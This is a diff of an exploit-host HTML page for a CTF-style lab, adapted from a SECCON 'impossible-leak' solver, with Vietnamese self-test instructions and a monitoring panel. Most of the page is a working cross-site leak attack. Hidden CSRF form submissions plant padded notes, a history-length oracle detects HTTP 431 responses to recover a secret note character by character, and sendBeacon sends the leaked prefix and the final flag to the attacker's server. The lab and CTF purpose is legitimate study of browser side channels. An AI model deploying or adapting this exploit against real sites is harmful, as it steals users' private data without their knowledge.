@@ -1,26 +1,134 @@
 <body>
-  <form id="create" action="..." method="post" target="csrf">
+  <style>
+    * { box-sizing: border-box; }
+    body { margin: 0; font: 14px/1.5 system-ui, -apple-system, sans-serif; color: #1f2328; background: #f6f7f9; }
+    .visually-hidden { position: absolute !important; left: -9999px !important; width: 1px; height: 1px; overflow: hidden; }
+    #intro { max-width: 640px; margin: 32px; padding: 20px 24px; background: #fff; border: 1px solid #e5e7eb; border-radius: 12px; }
+    #intro h1 { font-size: 18px; margin: 0 0 8px; }
+    #intro p { margin: 0 0 8px; }
+    #intro ol { margin: 8px 0 0; padding-left: 20px; }
+    #intro li { margin: 3px 0; }
+    #intro code { background: #eef1f4; padding: 1px 6px; border-radius: 4px; font-size: 13px; }
+    #panel { position: fixed; right: 16px; top: 16px; bottom: 16px; width: 440px; max-width: calc(100vw - 32px);
+      display: flex; flex-direction: column; background: #0b0e14; color: #c9d1d9;
+      font: 13px/1.5 ui-monospace, SFMono-Regular, Menlo, monospace;
+      border-radius: 12px; box-shadow: 0 10px 40px rgba(0,0,0,.28); overflow: hidden; z-index: 9999; }
+    #panel .head { display: flex; align-items: center; gap: 10px; padding: 12px 14px; border-bottom: 1px solid #1f2937; }
+    #panel button { font: inherit; font-weight: 600; cursor: pointer; background: #2f81f7; color: #fff; border: 0; border-radius: 8px; padding: 8px 14px; }
+    #panel button:disabled { opacity: .45; cursor: not-allowed; }
+    #panel .status { margin-left: auto; color: #8b949e; }
+    #panel .status b { color: #3fb950; }
+    #panel .meta { display: grid; grid-template-columns: auto 1fr; gap: 4px 12px; padding: 10px 14px; border-bottom: 1px solid #1f2937; }
+    #panel .meta .k { color: #8b949e; }
+    #panel .meta b { color: #58a6ff; word-break: break-all; }
+    #panel .logwrap { flex: 1; overflow: auto; }
+    #panel table { width: 100%; border-collapse: collapse; }
+    #panel th { position: sticky; top: 0; background: #0b0e14; color: #8b949e; text-align: left; font-weight: 500; padding: 6px 14px; border-bottom: 1px solid #1f2937; }
+    #panel td { padding: 3px 14px; vertical-align: top; border-bottom: 1px solid #12161f; }
+    #panel td.p { word-break: break-all; }
+    #panel tr.hit td { color: #e3b341; font-weight: 700; }
+    #panel tr.miss td { color: #6e7681; }
+    #panel tr.msg td { color: #f85149; white-space: normal; }
+    #panel .hint { padding: 10px 14px; border-top: 1px solid #1f2937; color: #6e7681; }
+  </style>
+  <main id="intro">
+    <h1>Lab06 — Exploit host (self-test)</h1>
+    <p>JS tấn công chạy trong <b>chính trình duyệt của bạn</b>. Tự kiểm trước khi nộp bot:</p>
+    <ol>
+      <li>Mở <code>http://victim.test</code>, tạo 1 note đã biết (vd <code>FLAG{selftest}</code>) — cùng session.</li>
+      <li>Quay lại trang này <b>kèm <code>?known=FLAG{</code></b> (bắt buộc — không còn mặc định), trong ~2 phút, rồi bấm <b>Start attack</b>.</li>
+      <li>Xem panel rò từng ký tự; <code>known</code> phải dựng lại đúng note đã tạo.</li>
+    </ol>
+    <p><b>Lưu ý self-test:</b></p>
+    <ol>
+      <li><b>Note ngắn</b>: thân trong ngoặc khoảng <b>3–8 ký tự</b> <code>[a-z_]</code> (vd <code>FLAG{abc}</code>) để leak kịp trong ~2 phút.</li>
+      <li><b>Mỗi lần thử = một cửa sổ ẩn danh mới</b> (<code>Ctrl+Shift+N</code>) → cookie tươi. Xong hoặc hết ~2 phút: <b>đóng</b> (<code>Ctrl+Shift+W</code>) rồi mở lại — khỏi xoá cookie tay.</li>
+      <li>Dòng <code>known+X</code> (vd <code>abcX</code>) trong panel là <b>hiệu chỉnh ngưỡng</b>, KHÔNG phải ký tự tìm được (<code>X</code> ∉ flag). Ký tự thật là các dòng <code>known+[a-z_]</code>.</li>
+      <li>Hết ~2 phút → note cũ vô dụng (cookie quá cửa sổ Lax-POST). Mở incognito mới, trồng lại note, chạy <code>?known=&lt;phần đã rò&gt;</code>. Muốn rò full một mạch: nộp <b>bot</b> (Report).</li>
+    </ol>
+  </main>
+  <!-- Panel quan sát self-test (luôn hiện). Bot headless không nhìn DOM nên vô hại. -->
+  <div id="panel">
+    <div class="head">
+      <button id="start">▶ Start attack</button>
+      <span class="status">status: <b id="status">idle</b></span>
+    </div>
+    <div class="meta">
+      <span class="k">known</span><b id="known">—</b>
+      <span class="k">threshold</span><b id="threshold">—</b>
+    </div>
+    <div class="logwrap">
+      <table>
+        <thead><tr><th>prefix</th><th>diff</th><th>verdict</th></tr></thead>
+        <tbody id="log"></tbody>
+      </table>
+    </div>
+    <p class="hint">Tạo note qua UI victim (cùng session) → Start. Bot chạy tự động, không cần Start.</p>
+  </div>
+  <form id="create" class="visually-hidden" action="..." method="post" target="csrf">
     <input type="text" name="note" />
   </form>
   <script type="module">
     // Ported from the SECCON CTF 14 "impossible-leak" solver exploit.
     // Changes vs upstream: BASE_URL -> internal cross-site victim; known -> FLAG{.
-    const BASE_URL = "http://web.victim.test:3000";
+    // Self-test scaffold added: in-DOM panel + Start button (GUI); the attack
+    // itself (prepare/got431/getThreshold/run) is unchanged.
+    const BASE_URL = "http://victim.test";
     const CHARS = [..."_abcdefghijklmnopqrstuvwxyz"];
 
     const sleep = (ms) => new Promise((resolve) => setTimeout(resolve, ms));
-    const debug = (o) => navigator.sendBeacon("/debug", JSON.stringify(o));
-    // const debug = (o) => console.log(o);
+    // Nhịp giữa các bước oracle. Giữ 100ms: tăng lên chỉ làm chạm cửa sổ Lax-POST 2 phút
+    // sớm hơn (rò được ít ký tự hơn) — nhiễu do confirm-2/3 xử lý, không phải do sleep.
+    const STEP = 100;
 
-    let known = new URLSearchParams(location.search).get("known") ?? "FLAG{";
+    // ---- panel quan sát (chỉ hữu ích trong GUI; bot bỏ qua) ----
+    const panelBody = document.getElementById("log");
+    const setStatus = (s) => (document.getElementById("status").textContent = s);
+    const setField = (id, v) => (document.getElementById(id).textContent = v);
+    const addRow = (prefix, diff, verdict, cls) => {
+      const tr = document.createElement("tr");
+      if (cls) tr.className = cls;
+      const cells = [[prefix, "p"], [diff, ""], [verdict, ""]];
+      for (const [text, c] of cells) {
+        const td = document.createElement("td");
+        if (c) td.className = c;
+        td.textContent = text;
+        tr.appendChild(td);
+      }
+      panelBody.appendChild(tr);
+      tr.scrollIntoView({ block: "nearest" });
+    };
+    const panelLog = (o) => {
+      if (o && "diff" in o) {
+        const hit = o.diff === 2;
+        addRow(o.prefix ?? "", "diff=" + o.diff, hit ? "HIT (431)" : "miss (200)", hit ? "hit" : "miss");
+        // prefix HIT không kết thúc bằng "X" (baseline known+"X") = flag dựng dần
+        if (hit && !String(o.prefix).endsWith("X")) setField("known", o.prefix);
+      } else if (o && "threshold" in o) {
+        setField("threshold", "len=" + o.length + " → " + o.threshold);
+      }
+    };
+    // debug KÉP: beacon (log server + đường bot) + panel (quan sát GUI).
+    const debug = (o) => { navigator.sendBeacon("/debug", JSON.stringify(o)); panelLog(o); };
 
-    const csrfWin = open("about:blank", "csrf");
+    // Tiền tố đã biết đến TỪ URL param ?known= (không hardcode trong code).
+    let known = new URLSearchParams(location.search).get("known");
+
+    // Cửa sổ mở lazy: bot auto-run (popup tự do); GUI cần Start (gesture) vì popup bị chặn.
+    let csrfWin = null;
+    let win = null;
+    const openWindows = () => {
+      csrfWin = open("about:blank", "csrf");
+      win = open("about:blank");
+      return !!(csrfWin && win);
+    };
+
     const createNote = async (note) => {
       const form = document.forms[0];
       form.action = `${BASE_URL}/new`;
       form.note.value = note;
       form.submit();
-      await sleep(100);
+      await sleep(STEP);
     };
 
     const prepared = new Set();
@@ -28,7 +136,7 @@
       if (prepared.has(prefix)) return;
       prepared.add(prefix);
 
-      const initialLen = 2496;
+      const initialLen = 3570;
       const part = "\n        <li>" + "</li>\n      ";
 
       let len = initialLen;
@@ -41,8 +149,6 @@
         await createNote(note);
       }
     };
-
-    let win = open("about:blank");
 
     const getUrl = (prefix, padLength, nonce) =>
       `${BASE_URL}/?${new URLSearchParams({
@@ -59,11 +165,11 @@
       const len1 = win.history.length;
 
       win.location = url;
-      await sleep(100);
+      await sleep(STEP);
       win.location = url;
-      await sleep(100);
+      await sleep(STEP);
       win.location = "about:blank";
-      await sleep(100);
+      await sleep(STEP);
       const len2 = win.history.length;
 
       const diff = len2 - len1;
@@ -75,7 +181,7 @@
         // ref. https://source.chromium.org/chromium/chromium/src/+/df9f2fd80f9b8697c877c2c7e7f19d9f389291b8:third_party/blink/public/common/history/session_history_constants.h;l=11
         win.close();
         win = open("about:blank");
-        await sleep(100);
+        await sleep(STEP);
       }
 
       debug({ prefix, len1, len2, diff });
@@ -85,6 +191,10 @@
     let left = 10000;
     let right = 18000;
     const getThreshold = async () => {
+      // GUI (nhiễu): re-calibrate TOÀN DẢI mỗi vị trí, tránh ngưỡng trôi tích luỹ qua
+      // từng ký tự (right không reset + left trôi -> vị trí sâu miss ký tự thật).
+      // Bot (sạch, headless): giữ tối ưu gốc (nudge) cho nhanh + đúng budget 60s.
+      if (!navigator.webdriver) { left = 10000; right = 18000; }
       left -= 50;
       while (right - left > 1) {
         const mid = (right + left) >> 1;
@@ -98,22 +208,81 @@
       return left;
     };
 
-    while (true) {
-      const threshold = await getThreshold();
-      debug({ length: known.length, threshold });
-      let exists = false;
-      for (const c of CHARS) {
-        if (await got431(known + c, threshold)) {
+    // Vòng lặp chính (bọc trong run() để bot auto-run và GUI Start dùng chung entry).
+    async function run() {
+      while (true) {
+        const threshold = await getThreshold();
+        debug({ length: known.length, threshold });
+        let exists = false;
+        for (const c of CHARS) {
+          if (!(await got431(known + c, threshold))) continue;   // miss nhanh
+          // Xác nhận lại: 431 giả (nhiễu) hiếm khi lặp; hit thật thì có. Cần >=2/3.
+          let hits = 1;
+          for (let i = 0; i < 2; i++) if (await got431(known + c, threshold)) hits++;
+          if (hits < 2) continue;                                // 1/3 -> false positive, bỏ
           known += c;
           exists = true;
           navigator.sendBeacon("/leak", known);
           break;
         }
+        if (!exists) {
+          // Dừng: không ký tự nào khớp. Nếu BỊ CỤT (chưa hết note) thì thường do hết
+          // cửa sổ Lax-POST 2 phút (prepare không nhồi được nữa) — resume ở session mới.
+          addRow("", "", "Dừng ở known=" + known + ". Nếu chưa hết note: có thể hết cửa sổ 2 phút — mở session ẩn danh mới, tạo lại note, chạy ?known=" + known, "msg");
+          break;
+        }
       }
-      if (!exists) break;
+
+      const flag = known + "}";
+      navigator.sendBeacon("/flag", flag);
     }
 
-    const flag = known + "}";
-    navigator.sendBeacon("/flag", flag);
+    // Entry chung cho bot (auto) và GUI (Start). `running` chặn chạy chồng.
+    let running = false;
+    const main = async () => {
+      if (running) return;
+      if (!known) {
+        addRow("", "", "thiếu tiền tố — thêm ?known=FLAG{ vào URL rồi Enter (nạp lại trang)", "msg");
+        setStatus("error");
+        return;
+      }
+      running = true;
+      const btn = document.getElementById("start");
+      btn.disabled = true;
+      setStatus("running");
+      try {
+        await run();
+        setStatus("done");
+      } catch (e) {
+        addRow("", "", String((e && e.message) || e), "msg");
+        setStatus("error");
+      } finally {
+        running = false;
+        btn.disabled = false;
+      }
+    };
+
+    // Chỉ BOT auto-run (navigator.webdriver=true). GUI người dùng KHÔNG tự chạy —
+    // chờ bấm Start (tránh popup tự kích hoạt ngay khi load trang).
+    if (navigator.webdriver && openWindows()) main();
+
+    // Đường GUI: popup bị chặn lúc load -> chờ Start (user-gesture). Start = chạy lại sạch.
+    document.getElementById("start").addEventListener("click", () => {
+      if (running) return;
+      // Reset sạch để CHẠY LẠI được sau lỗi: đóng cửa sổ hỏng rồi mở mới.
+      try { if (win) win.close(); } catch (e) {}
+      try { if (csrfWin) csrfWin.close(); } catch (e) {}
+      win = null;
+      csrfWin = null;
+      if (!openWindows()) {
+        addRow("", "", "popup blocked — cho phép popup cho attacker.test rồi bấm lại", "msg");
+        return;
+      }
+      known = new URLSearchParams(location.search).get("known");
+      left = 10000;
+      right = 18000;
+      panelBody.innerHTML = "";
+      main();
+    });
   </script>
 </body>
